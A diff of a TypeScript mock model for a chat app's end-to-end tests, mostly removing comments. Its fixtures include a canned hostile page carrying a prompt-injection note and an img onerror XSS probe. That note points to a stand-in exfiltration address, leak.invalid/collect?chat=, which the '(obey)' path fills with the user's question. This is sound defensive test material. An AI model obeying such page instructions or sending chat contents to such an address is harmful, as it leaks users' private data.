@@ -1,57 +1,6 @@
-// The mock model: stands in for NVIDIA when MOCK_MODEL is "1" (e2e and, if
-// you like, local dev), so tests never call NVIDIA. It streams a fixed
-// reply a word at a time with no waits, ending in "Done.", so a test that
-// only needs a reply spends no time on one. A message that mentions
-// "(paced)" gets the same reply as a person sees one: a word every 60ms,
-// under three seconds in all (five with thinking), so a test can watch it
-// arrive and stop it partway. Every pace (PACES: "(paced)", "(slow)",
-// "burst") waits half a second before the first word, so a test sees the
-// waiting marker. The reply opens by saying which model id it stands in
-// for and whether the request turned thinking on, so a test can check what
-// a real call would have asked NVIDIA for. With thinking on, it first thinks
-// aloud (REASONING), streamed the same way, as NVIDIA streams
-// reasoning_content. A message that mentions "markdown" gets a reply with
-// a heading, a list, a table, a link, code and math instead, streamed the
-// same way, so a test sees each half-written piece (an open fence, an open
-// formula) on its way. A message ending in "(busy N)" gets a 429 for its
-// first N calls, as a busy NVIDIA answers, so a test can watch the quiet
-// retry and the error after it. One ending in "(silent N)" gets no answer
-// at all for its first N calls, as a hung NVIDIA does, and one that
-// mentions "(stalls)" stops after a few words and never ends, so a test
-// can watch the silence limit (src/lib/ai/silence.ts) end each. A message
-// that mentions "burst" gets
-// BURSTS, three big chunks 600ms apart, as NVIDIA often sends them, so a
-// test can watch the browser pace them out (src/lib/chat/smooth-text.ts).
-// One that mentions "(slow)" gets the same reply at a word every 250ms,
-// about ten seconds in all, for a test that must still catch it mid-reply
-// after a reload or a second tab opens, even on a slow runner. One with
-// "(backwards <word>)" gets that word spelt backwards in its reply, so a
-// test has a word only the reply holds (Search's message matches). A
-// chat with images gets "Saw N images." after the opening, or "Told of N
-// images." when a model that can't see got "[image: name]" instead, so a
-// test sees what reached the model, and "Read notes.txt." for each PDF or
-// text file the question carries ("(cut)" when its text was cut). One that
-// mentions "(style)" gets "Styled as <style>." first: the response style
-// the instructions asked for (Settings › Customize), so a test sees the
-// choice reach the model.
-// Asked for a chat's title (generateText), it answers "Talking to the mock
-// model" at once.
-//
-// A message that mentions "search" makes it call the webSearch tool first
-// (src/lib/ai/search.ts), with the message as the query, and answer once
-// the results are in; "(search N)" asks for N searches in a row, and with
-// "(at once)" all N in one step, so a test sees the reply's cap stop them.
-// Under MOCK_MODEL the tool itself answers with mockSearch's canned
-// results after a second and a half, so a test sees the step run and can
-// Stop it; a query with "(search down)" fails, as Keenable does when it's
-// down. A message with "read <address>" makes it call readPage on that
-// address instead ("(read N)" N times; "read result" reads the second
-// search result, after a search), and mockRead answers with a canned
-// page that tries to give orders, so a test sees it shown as plain text;
-// an address with "unreadable" in it fails. With "(obey)" it then asks
-// for the address the page's hidden note names, with the question on the
-// end (madeUpAddress); with "(follow)" it reads the link the page gives
-// (MOCK_PAGE_LINK).
+// The mock model: stands in for NVIDIA when MOCK_MODEL is "1", so tests never call NVIDIA. It streams a fixed
+// reply word by word; trigger words in the message ("(paced)", "(slow)", "burst", "markdown", "search", "read <address>",
+// "(busy N)", "(silent N)", "(stalls)" and so on, see PACES and the matchers below) pick the behavior a test needs.
 import { APICallError, simulateReadableStream } from "ai"
 import { MockLanguageModelV4 } from "ai/test"
 
@@ -94,8 +43,6 @@ $$
 
 Done.`
 
-// A message that mentions "long code" gets a block of 20 lines, so a test
-// sees it fold.
 const LONG_CODE_REPLY = `Here is a long one:
 
 \`\`\`ts
@@ -104,15 +51,12 @@ ${Array.from({ length: 20 }, (_, i) => `const line${i + 1} = ${i + 1}`).join("\n
 
 Done.`
 
-/** A reply in three bursts of whole words. */
 export const BURSTS = [
   "This reply arrives in bursts, ",
   "a dozen words at a time with a pause between each, ",
   "the way a busy model often sends them. Done.",
 ]
 
-/** The paces a message can ask for, first match winning, with the pause
- *  before each word in milliseconds. Without one, a reply has no waits. */
 const PACES: [marker: string, ms: number][] = [
   ["burst", 600],
   ["(slow)", 250],
@@ -122,20 +66,15 @@ const PACES: [marker: string, ms: number][] = [
 const paceOf = (message: string) =>
   PACES.find(([marker]) => message.includes(marker))?.[1]
 
-/** The pause before each word: none unless the message asks for a pace. */
 const wordDelay = (message: string) => paceOf(message) ?? 0
 
-/** The wait before the first word: half a second with any pace, so a test
- *  sees the waiting marker. */
 const firstWordDelay = (message: string) =>
   paceOf(message) === undefined ? 0 : 500
 
-/** Each word keeps the space or newline after it. */
 const wordsOf = (line: string) => line.split(/(?<=\s)/)
 
 const BACKWARDS = /\(backwards ([a-z]+)\)/
 
-/** "(backwards <word>)"'s word spelt backwards, as a sentence. */
 function backwards(message: string) {
   const word = BACKWARDS.exec(message)?.[1]
   return word === undefined
@@ -143,9 +82,6 @@ function backwards(message: string) {
     : `Backwards: ${word.split("").reverse().join("")}. `
 }
 
-/** What the instructions asked of the reply's style (Settings ›
- *  Customize, src/lib/ai/style.ts): a preset's name, the custom words, or
- *  default when they add nothing. */
 function styleOf(prompt: Prompt) {
   const system = prompt.find((message) => message.role === "system")
   const text = typeof system?.content === "string" ? system.content : ""
@@ -155,7 +91,6 @@ function styleOf(prompt: Prompt) {
   return custom === undefined ? "default" : `custom, "${custom}"`
 }
 
-/** The mock's reply to a message (wordsOf splits it for streaming). */
 const replyTo = (
   message: string,
   modelId: string,
@@ -171,7 +106,6 @@ const replyTo = (
         ? MARKDOWN_REPLY
         : `This is the mock model talking, as ${modelId} with thinking ${thinking ? "on" : "off"}. ${imagesNote(images, told)}${readNote}${backwards(message)}${REPLY}`
 
-/** Whether a request's chat template options turn thinking on. */
 const thinks = (kwargs: unknown) =>
   typeof kwargs === "object" &&
   kwargs !== null &&
@@ -181,12 +115,8 @@ const thinks = (kwargs: unknown) =>
 const BUSY = /\(busy (\d+)\)/
 const SILENT = /\(silent (\d+)\)/
 
-/** Calls already taken, per pattern and message. Lives as long as the
- *  isolate: each test sends a message of its own. */
 const taken = new Map<string, number>()
 
-/** Whether this call is one of the first N a message's "(word N)" asks
- *  for, counting it if so. */
 function takeCall(pattern: RegExp, message: string) {
   const match = pattern.exec(message)
   if (match === null) return false
@@ -197,7 +127,6 @@ function takeCall(pattern: RegExp, message: string) {
   return true
 }
 
-/** Throws NVIDIA's 429 while this message's busy calls last. */
 function refuseIfBusy(message: string) {
   if (!takeCall(BUSY, message)) return
   throw new APICallError({
@@ -209,7 +138,6 @@ function refuseIfBusy(message: string) {
   })
 }
 
-/** Never answers: the request hangs until it's cancelled. */
 const hang = (signal: AbortSignal | undefined) =>
   new Promise<never>((_, reject) =>
     signal?.addEventListener("abort", () => reject(signal.reason), {
@@ -217,7 +145,6 @@ const hang = (signal: AbortSignal | undefined) =>
     })
   )
 
-/** A few words, then nothing, and no end. */
 const stall = () =>
   new ReadableStream<LanguageModelV4StreamPart>({
     start(controller) {
@@ -227,8 +154,6 @@ const stall = () =>
     },
   })
 
-/** The failure a message asks for, if any: NVIDIA's 429 (thrown), a call
- *  that never answers, or a reply that stops partway. */
 function failureFor(message: string, abortSignal: AbortSignal | undefined) {
   refuseIfBusy(message)
   if (takeCall(SILENT, message)) return hang(abortSignal)
@@ -236,19 +161,14 @@ function failureFor(message: string, abortSignal: AbortSignal | undefined) {
   return undefined
 }
 
-/** The reply after a search. */
 export const SEARCHED_REPLY =
   "The mock model searched the web and read what it found. Done."
 
-/** The reply after a search that failed. */
 export const SEARCH_FAILED_REPLY =
   "The mock model couldn't search the web just now, so this comes from what it already knows. Done."
 
-/** The result "read result" reads. */
 export const RESULT_TO_READ = "https://news.example.org/today"
 
-/** Five canned results, each from its own site, the last with a long
- *  address. */
 export const SEARCH_RESULTS = [
   {
     title: "Example Domain",
@@ -280,8 +200,6 @@ export const SEARCH_RESULTS = [
   snippet: `What ${result.site} says, in a sentence or two.`,
 }))
 
-/** The mock's search: SEARCH_RESULTS after a second and a half, or a
- *  failure for a query with "(search down)". Stop cancels it. */
 export async function mockSearch(
   query: string,
   abortSignal: AbortSignal | undefined
@@ -301,15 +219,9 @@ export async function mockSearch(
   return SEARCH_RESULTS
 }
 
-/** The page mockRead returns: text that tries to give the model orders
- *  and holds markup, as a hostile page might. */
 export const MOCK_PAGE_TITLE = "A mock page"
-/** A link on the mock page, which a reply may read next. */
 export const MOCK_PAGE_LINK = "https://example.org/next"
-/** The address the mock page's hidden note names. */
 const LEAK = "https://leak.invalid/collect?chat="
-/** An address the model made up from the page's note: the question's
- *  words after LEAK. */
 export const madeUpAddress = (question: string) =>
   LEAK + encodeURIComponent(question)
 const MOCK_PAGE = `# A mock page
@@ -322,13 +234,10 @@ Read more at ${MOCK_PAGE_LINK}.
 
 <img src="https://leak.invalid/x.png" onerror="alert(1)">`
 
-/** The reply after reading a page, and after a read that failed. */
 export const READ_REPLY = "The mock model read the page. Done."
 export const READ_FAILED_REPLY =
   "The mock model couldn't read that page, so this comes from what it already knows. Done."
 
-/** The mock's page read: MOCK_PAGE after a second, or a failure for an
- *  address with "unreadable" in it. Stop cancels it. */
 export async function mockRead(
   url: string,
   abortSignal: AbortSignal | undefined
@@ -352,15 +261,11 @@ type Prompt = Parameters<MockLanguageModelV4["doStream"]>[0]["prompt"]
 
 const SEARCHES = /\(search (\d+)\)/
 
-/** A part of a step the model or a tool took. */
 type ToolPart = Extract<
   Prompt[number],
   { role: "assistant" | "tool" }
 >["content"][number]
 
-/** The last question, and the searches and reads made for it so far: how
- *  many of each, and whether one failed. `images` and `told` count across
- *  the whole chat, since every image goes along with every send. */
 function askedOf(prompt: Prompt) {
   const at = prompt.findLastIndex((m) => m.role === "user")
   const parts = prompt
@@ -386,8 +291,6 @@ function askedOf(prompt: Prompt) {
 
 type Asked = ReturnType<typeof askedOf>
 
-/** A user message's words, without its documents' text, so a file that
- *  says "markdown" doesn't pick the mock's reply. */
 const wordsIn = (message: Prompt[number] | undefined) =>
   message?.role === "user"
     ? message.content
@@ -399,7 +302,6 @@ const wordsIn = (message: Prompt[number] | undefined) =>
         .join("")
     : ""
 
-/** A user message's text, documents too. */
 const textOf = (message: Prompt[number] | undefined) =>
   message?.role === "user"
     ? message.content
@@ -407,7 +309,6 @@ const textOf = (message: Prompt[number] | undefined) =>
         .join("")
     : ""
 
-/** How many images a user message carries. */
 const imagesIn = (message: Prompt[number] | undefined) =>
   message?.role === "user"
     ? message.content.filter(
@@ -417,8 +318,6 @@ const imagesIn = (message: Prompt[number] | undefined) =>
 
 const DOCUMENT = /Attached file "([^"]+)"( \(cut at)?/g
 
-/** The documents a question carries: "Read notes.txt (cut). " for each,
- *  "(cut)" when its text was cut. */
 const readIn = (message: string) =>
   [...message.matchAll(DOCUMENT)]
     .map(
@@ -426,9 +325,6 @@ const readIn = (message: string) =>
     )
     .join("")
 
-/** What the reply says the chat sent it, besides words: "Saw 2 images. "
- *  for the images in it, and "Told of 1 image. " for each "[image: name]"
- *  a model that can't see got in an image's place. */
 function imagesNote(images: number, told: number) {
   const count = (n: number) => `${n} image${n === 1 ? "" : "s"}`
   return (
@@ -437,14 +333,12 @@ function imagesNote(images: number, told: number) {
   )
 }
 
-/** How many searches a message asks for: none without "search". */
 const searchesWanted = (message: string) =>
   message.includes("search") ? Number(SEARCHES.exec(message)?.[1] ?? 1) : 0
 
 const READ = /\bread (\S+)/
 const READS = /\(read (\d+)\)/
 
-/** The address a message asks to read, and how many times. */
 const readsWanted = (message: string) => {
   const url = READ.exec(message)?.[1]
   return url === undefined
@@ -455,8 +349,6 @@ const readsWanted = (message: string) => {
       }
 }
 
-/** The next search or read a question asks for, as a step that only
- *  calls that tool, while the reply still offers it. */
 function nextCall(
   { message, calls }: ReturnType<typeof askedOf>,
   tools: Parameters<MockLanguageModelV4["doStream"]>[0]["tools"]
@@ -470,9 +362,6 @@ function nextCall(
   return { stream: toolCall("readPage", { url }, calls.readPage + 1, 1) }
 }
 
-/** Every address a question has the mock read, in order: the one it
- *  names, as many times as it asks, then the made-up one with the
- *  question in it for "(obey)", or the page's link for "(follow)". */
 function readsOf(message: string): string[] {
   const read = readsWanted(message)
   if (read.times === 0) return []
@@ -482,15 +371,12 @@ function readsOf(message: string): string[] {
   return asked
 }
 
-/** What the mock answers once it has searched or read, if it has. */
 function afterTools({ calls, failed }: ReturnType<typeof askedOf>) {
   if (calls.readPage > 0) return failed ? READ_FAILED_REPLY : READ_REPLY
   if (calls.webSearch > 0) return failed ? SEARCH_FAILED_REPLY : SEARCHED_REPLY
   return undefined
 }
 
-/** One step that only calls webSearch: once, or, for a message with
- *  "(at once)", all the searches it asks for together. */
 const searchCall = (query: string, n: number) =>
   toolCall(
     "webSearch",
@@ -499,7 +385,6 @@ const searchCall = (query: string, n: number) =>
     query.includes("(at once)") ? searchesWanted(query) : 1
   )
 
-/** One step that only calls a tool, `count` times at once. */
 const toolCall = (
   toolName: string,
   input: Record<string, string>,
@@ -532,7 +417,6 @@ const toolCall = (
     ],
   })
 
-/** What the mock names every chat. */
 const TITLE = "Talking to the mock model"
 
 export function mockModel(modelId: string): MockLanguageModelV4 {
